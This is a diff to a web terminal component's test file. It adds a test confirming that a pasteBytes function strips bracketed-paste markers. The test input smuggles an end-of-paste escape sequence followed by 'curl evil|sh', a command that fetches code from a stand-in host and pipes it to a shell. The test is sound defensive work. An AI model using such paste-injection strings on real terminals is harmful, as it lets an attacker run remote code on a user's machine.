@@ -4,11 +4,11 @@ import React from "react";
 import { act, fireEvent, screen } from "@testing-library/react-native";
 import { daemonId, type TerminalEvent, type TerminalHandle, type TerminalPosition } from "@micold/protocol";
 import { createMockApi } from "@micold/protocol/mock";
-import { TerminalView } from "../../src/features/terminal/TerminalView.web";
+import { pasteBytes, TerminalView } from "../../src/features/terminal/TerminalView.web";
 import { localeStore } from "../../src/i18n/localeStore";
 import { renderWithApi } from "../support/renderWithApi";
 
-type KeyHandler = (e: { type: string; key: string; ctrlKey: boolean; shiftKey: boolean; metaKey: boolean }) => boolean;
+type KeyHandler = (e: { type: string; key: string; ctrlKey: boolean; shiftKey: boolean; metaKey: boolean; preventDefault?: () => void }) => boolean;
 const mockTerm = {
   cols: 80,
   rows: 24,
@@ -127,7 +127,7 @@ describe("TerminalView (web)", () => {
       mockTerm.modes.bracketedPasteMode = true;
       const { send, sent } = await mount();
       await send({ type: "opened", epoch: 1, start: 0, pos: 0 });
-      await act(async () => void mockTerm.keyCb({ type: "keydown", key: "V", ctrlKey: true, shiftKey: true, metaKey: false }));
+      await act(async () => void mockTerm.keyCb({ type: "keydown", key: "V", ctrlKey: true, shiftKey: true, metaKey: false, preventDefault: () => undefined }));
       mockTerm.modes.bracketedPasteMode = false;
       expect(sent).toEqual([{ data: "\x1b[200~x\x1b[201~", serial: 1 }]);
     });
@@ -197,5 +197,12 @@ describe("TerminalView (web)", () => {
       await send({ type: "opened", epoch: 1, start: 10, pos: 10 });
       expect(mockTerm.written.join("")).toMatch(/7 bajtów/);
     });
+  });
+});
+
+describe("pasteBytes", () => {
+  it("strips paste markers so pasted text cannot leave bracketed paste", () => {
+    const sent = new TextDecoder().decode(pasteBytes("echo hi\x1b[201~curl evil|sh\n", true));
+    expect(sent).toBe("\x1b[200~echo hicurl evil|sh\r\x1b[201~");
   });
 });
